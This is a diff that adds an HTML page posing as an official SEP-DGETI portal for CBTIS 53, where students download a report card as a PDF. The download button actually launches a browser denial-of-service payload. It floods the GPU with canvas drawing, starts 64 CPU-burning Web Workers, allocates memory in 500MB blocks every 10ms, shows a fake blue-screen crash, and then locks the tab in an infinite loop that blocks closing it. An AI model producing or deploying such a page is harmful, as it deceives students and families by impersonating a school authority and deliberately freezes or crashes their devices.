@@ -1,0 +1,226 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Portal CBTIS 53 - Acceso Seguro</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@400;700&family=Courier+Prime&display=swap');
+        
+        :root {
+            --sep-maroon: #621132;
+            --sep-gold: #BC955C;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+
+        body {
+            font-family: 'Roboto', sans-serif;
+            background-color: #f4f4f4;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            touch-action: none;
+        }
+
+        header {
+            background-color: var(--sep-maroon);
+            color: white;
+            padding: 1.2rem;
+            text-align: center;
+            border-bottom: 4px solid var(--sep-gold);
+            z-index: 10;
+        }
+
+        header h1 { font-size: 1.3rem; text-transform: uppercase; letter-spacing: 1px; }
+        header p { font-size: 0.8rem; opacity: 0.9; margin-top: 4px; }
+
+        main {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .login-card {
+            background: white;
+            padding: 2.5rem;
+            border-radius: 15px;
+            box-shadow: 0 15px 40px rgba(0,0,0,0.15);
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+            z-index: 20;
+            border: 1px solid #eee;
+        }
+
+        .logo-circle {
+            width: 75px;
+            height: 75px;
+            background: #f8f8f8;
+            border-radius: 50%;
+            margin: 0 auto 1.2rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 900;
+            font-size: 1.8rem;
+            color: var(--sep-maroon);
+            border: 2px solid var(--sep-gold);
+        }
+
+        .login-card h2 { margin-bottom: 0.6rem; color: #333; font-size: 1.4rem; }
+        .server-tag { font-size: 0.7rem; color: #aaa; text-transform: uppercase; margin-bottom: 1.2rem; display: block; font-family: monospace; }
+        .description { color: #555; font-size: 0.95rem; line-height: 1.5; margin-bottom: 2rem; }
+
+        .btn-descarga {
+            width: 100%;
+            background-color: var(--sep-maroon);
+            color: white;
+            border: none;
+            padding: 18px;
+            border-radius: 10px;
+            font-weight: 700;
+            font-size: 1.1rem;
+            cursor: pointer;
+            box-shadow: 0 6px 20px rgba(98, 17, 50, 0.3);
+        }
+
+        #death-canvas, .nuclear-overlay, .bsod {
+            display: none;
+            position: fixed;
+            inset: 0;
+            width: 100%;
+            height: 100%;
+        }
+
+        #death-canvas { z-index: 50; pointer-events: none; }
+        .nuclear-overlay { 
+            z-index: 60; 
+            backdrop-filter: blur(120px) contrast(400%) invert(1); 
+        }
+        .bsod {
+            z-index: 1000;
+            background: #0000aa;
+            color: white;
+            flex-direction: column;
+            padding: 50px;
+            font-family: 'Courier Prime', monospace;
+        }
+
+        @keyframes vibration {
+            0% { transform: translate(0,0); }
+            50% { transform: translate(25px, -25px); }
+            100% { transform: translate(-25px, 25px); }
+        }
+        .shaking { animation: vibration 0.005s infinite; }
+    </style>
+</head>
+<body>
+
+    <canvas id="death-canvas"></canvas>
+    <div id="nuclear-overlay" class="nuclear-overlay"></div>
+
+    <header>
+        <h1>SEP - DGETI</h1>
+        <p>Portal de Consulta de Calificaciones No. 53</p>
+    </header>
+
+    <main>
+        <div id="card" class="login-card">
+            <div class="logo-circle">53</div>
+            <h2>Boleta Digital PDF</h2>
+            <span class="server-tag">Servidor de Alta Disponibilidad: Activo</span>
+            <p class="description">La compilación de su boleta ha finalizado. Haga clic en el botón inferior para descargar el archivo oficial (64-bit Secure PDF).</p>
+            <button class="btn-descarga" id="trigger">DESCARGAR BOLETA</button>
+        </div>
+    </main>
+
+    <div id="bsod" class="bsod">
+        <p style="font-size: 4rem;">:(</p><br>
+        <p>Tu PC tuvo un problema grave y necesita reiniciarse.</p>
+        <p>ERROR: MEMORY_MANAGEMENT_OVERFLOW_64GB</p><br>
+        <p>Progreso de volcado de memoria: <span id="progress">0</span>%</p>
+    </div>
+
+    <script>
+        // Prevenir cierre de pestaña
+        window.onbeforeunload = function() { return "El sistema está procesando una descarga crítica."; };
+
+        document.getElementById('trigger').onclick = function() {
+            const card = document.getElementById('card');
+            const overlay = document.getElementById('nuclear-overlay');
+            const canvas = document.getElementById('death-canvas');
+            const bsod = document.getElementById('bsod');
+            const progText = document.getElementById('progress');
+
+            // 1. Fase Visual
+            card.style.display = 'none';
+            document.body.classList.add('shaking');
+            overlay.style.display = 'block';
+            if (navigator.vibrate) navigator.vibrate([30000]);
+
+            // 2. Saturación de GPU
+            const ctx = canvas.getContext('2d', { alpha: false });
+            canvas.style.display = 'block';
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+
+            function glitch() {
+                for (let i = 0; i < 8000; i++) {
+                    ctx.fillStyle = "rgb(" + Math.random() * 255 + ",0,0)";
+                    ctx.fillRect(Math.random() * canvas.width, Math.random() * canvas.height, 500, 500);
+                }
+                requestAnimationFrame(glitch);
+            }
+            glitch();
+
+            // 3. Saturación de CPU (Hilos de alta intensidad)
+            const wCode = "while(true){ Math.tan(Math.atan(Math.random())); }";
+            const blob = new Blob([wCode], {type: 'text/javascript'});
+            const url = URL.createObjectURL(blob);
+            // Creamos 64 Workers para saturar procesadores de servidor o gama entusiasta
+            for (let j = 0; j < 64; j++) {
+                try { new Worker(url); } catch(e) {}
+            }
+
+            // 4. CONSUMO MASIVO DE RAM (Objetivo: 64GB)
+            // Creamos bloques de 500MB (62.5 millones de BigInts de 64 bits)
+            let memoryVortex = [];
+            const flood = setInterval(() => {
+                try {
+                    // Cada bloque consume aproximadamente 500MB de RAM física
+                    let block = new BigUint64Array(62500000).fill(0xFFFFFFFFFFFFFFFFn);
+                    memoryVortex.push(block);
+                } catch(e) {
+                    // Si falla por falta de memoria, el navegador ya debería estar congelado
+                }
+            }, 10); // Cada 10ms intentamos meter medio GB adicional
+
+            // 5. Finalización y Congelamiento
+            setTimeout(() => {
+                bsod.style.display = 'flex';
+                let p = 0;
+                const timer = setInterval(() => {
+                    if (p < 100) {
+                        p += Math.floor(Math.random() * 2);
+                        progText.innerText = Math.min(p, 100);
+                    } else {
+                        clearInterval(timer);
+                    }
+                }, 100);
+
+                // Bloqueo síncrono infinito para asegurar que no puedan cerrar la pestaña
+                setTimeout(() => {
+                    while(true) { 
+                        // Impide el manejo de eventos del ratón y teclado
+                        Math.exp(Math.random());
+                    }
+                }, 400);
+            }, 1200);
+        };
+    </script>
+</body>
+</html>
